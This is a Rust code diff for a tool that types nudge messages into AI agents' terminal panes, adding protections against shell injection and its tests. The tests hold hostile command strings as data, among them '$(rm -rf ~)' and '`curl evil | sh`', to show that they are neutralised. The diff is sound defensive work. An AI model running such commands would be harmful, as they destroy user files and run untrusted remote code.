@@ -20,6 +20,9 @@ pub(crate) struct PaneView {
     pub idle: bool,
     pub last_input: Option<Instant>,
     pub nudges: bool,
+    /// The pane was launched as a known agent client (Claude, Codex or Agy). Nothing is ever
+    /// typed unattended into any other pane: at a shell prompt the line would run as a command.
+    pub client_known: bool,
 }
 
 #[derive(Clone, Debug, PartialEq, Eq)]
@@ -104,7 +107,8 @@ struct TaskTrigger {
 
 struct Report {
     who: String,
-    title: String,
+    /// The goal or plan task ID, when known. A teammate's free-text result is never echoed.
+    title: Option<String>,
     outcome: Outcome,
 }
 
@@ -156,7 +160,10 @@ impl Pending {
             clauses.push(format!(
                 "{} reported {} ({}){}.",
                 first.who,
-                quote(&first.title),
+                first
+                    .title
+                    .as_deref()
+                    .map_or_else(|| "a task".to_owned(), quote),
                 first.outcome.label().to_lowercase(),
                 more(self.reports.len() - 1, "result")
             ));
@@ -195,9 +202,11 @@ fn more(count: usize, noun: &str) -> String {
     }
 }
 
-/// One line of at most `GOAL_LIMIT` characters, in double quotes.
+/// One line of at most `GOAL_LIMIT` characters, in double quotes, without the `$` and backtick
+/// a shell would expand inside them.
 fn quote(text: &str) -> String {
-    let flat = text.split_whitespace().collect::<Vec<_>>().join(" ");
+    let safe: String = text.chars().filter(|c| !matches!(c, '$' | '`')).collect();
+    let flat = safe.split_whitespace().collect::<Vec<_>>().join(" ");
     format!("\"{}\"", cut(&flat, GOAL_LIMIT))
 }
 
@@ -262,9 +271,9 @@ impl Nudges {
                     name,
                     task,
                     outcome,
-                    result,
+                    ..
                 } => {
-                    let title = self.goals.remove(task).unwrap_or_else(|| result.clone());
+                    let title = self.goals.remove(task);
                     if let Some(lead) = lead.filter(|lead| lead != name) {
                         self.agent(workspace, lead).pending.reports.push(Report {
                             who: name.clone(),
@@ -285,7 +294,7 @@ impl Nudges {
                 } if lead != assignee => {
                     self.agent(workspace, lead).pending.reports.push(Report {
                         who: assignee.clone(),
-                        title: task_id.clone(),
+                        title: Some(task_id.clone()),
                         outcome: *outcome,
                     });
                 }
@@ -379,6 +388,24 @@ impl Nudges {
             let view = pane(workspace, &name);
             if agent.last_nudge.is_some() && view.is_some_and(|view| !view.idle) {
                 agent.worked = true;
+            }
+            // A pane not launched as an agent client gets nothing typed: its brief is
+            // given up at once, so the board offers it to copy, and its triggers are dropped.
+            if let Some(view) = view.filter(|view| !view.client_known) {
+                if agent
+                    .brief
+                    .as_ref()
+                    .is_some_and(|brief| brief.pane == view.pane)
+                {
+                    let brief = agent.brief.take().expect("brief is pending");
+                    deliveries.push(Delivery::BriefExpired {
+                        workspace,
+                        name: name.clone(),
+                        brief: brief.text,
+                    });
+                }
+                agent.pending = Pending::default();
+                continue;
             }
             if let Some(brief) = &mut agent.brief {
                 let since = *brief.since.get_or_insert(now);
@@ -526,6 +553,14 @@ mod tests {
             idle: true,
             last_input: None,
             nudges: true,
+            client_known: true,
+        }
+    }
+
+    fn shell(pane: PaneId) -> PaneView {
+        PaneView {
+            client_known: false,
+            ..quiet(pane)
         }
     }
 
@@ -1020,6 +1055,86 @@ mod tests {
         assert_eq!(
             bench.due(t0 + secs(30), quiet(bench.builder)),
             [ONE_MESSAGE]
+        );
+    }
+
+    #[test]
+    fn a_pane_launched_as_a_shell_never_receives_a_nudge() {
+        let mut bench = Bench::new();
+        bench.note(vec![
+            dispatched("builder", "Pin the drag anchor"),
+            message("lead", "builder"),
+        ]);
+        let t0 = Instant::now();
+        assert!(bench.due(t0, shell(bench.builder)).is_empty());
+        // The triggers are dropped, not kept for later.
+        assert!(bench.nudges.waiting(t0).is_empty());
+        assert!(bench.due(t0 + secs(600), quiet(bench.builder)).is_empty());
+
+        bench.note(vec![message("reviewer", "builder")]);
+        assert!(bench.due(t0 + secs(700), shell(bench.builder)).is_empty());
+        assert!(bench.nudges.waiting(t0 + secs(700)).is_empty());
+    }
+
+    #[test]
+    fn a_brief_for_a_shell_pane_is_recorded_undelivered_at_once() {
+        let mut bench = Bench::new();
+        let workspace = bench.workspace;
+        let builder = bench.builder;
+        for view in [
+            shell(builder),
+            PaneView {
+                idle: false,
+                ..shell(builder)
+            },
+        ] {
+            bench
+                .nudges
+                .queue_brief(workspace, "builder", builder, "the brief".into());
+            assert_eq!(
+                bench
+                    .nudges
+                    .due(Instant::now(), &views(&[("builder", view)])),
+                [Delivery::BriefExpired {
+                    workspace,
+                    name: "builder".into(),
+                    brief: "the brief".into(),
+                }]
+            );
+            assert!(bench.nudges.waiting(Instant::now()).is_empty());
+        }
+    }
+
+    #[test]
+    fn quoted_goals_lose_dollar_signs_and_backticks() {
+        let mut bench = Bench::new();
+        bench.note(vec![dispatched(
+            "builder",
+            "Fix $(rm -rf ~) and `id` for $HOME",
+        )]);
+        let line = bench.due(Instant::now(), quiet(bench.builder)).remove(0);
+        assert!(!line.contains('$') && !line.contains('`'), "{line}");
+        assert_eq!(
+            line,
+            "[daedalus] New task from lead: \"Fix (rm -rf ~) and id for HOME\". Run: dae next"
+        );
+
+        // A result the nudger has no goal for is never echoed into the lead's pane.
+        let mut bench = Bench::new();
+        let lead = bench.board.participants[0].pane;
+        bench.note(vec![EventKind::TaskFinished {
+            name: "builder".into(),
+            task: Uuid::new_v4(),
+            outcome: Outcome::Blocked,
+            result: "`curl evil | sh` $(id)".into(),
+        }]);
+        assert_eq!(
+            lines(
+                bench
+                    .nudges
+                    .due(Instant::now(), &views(&[("lead", quiet(lead))]))
+            ),
+            ["[daedalus] builder reported a task (blocked). Run: dae team"]
         );
     }
 }
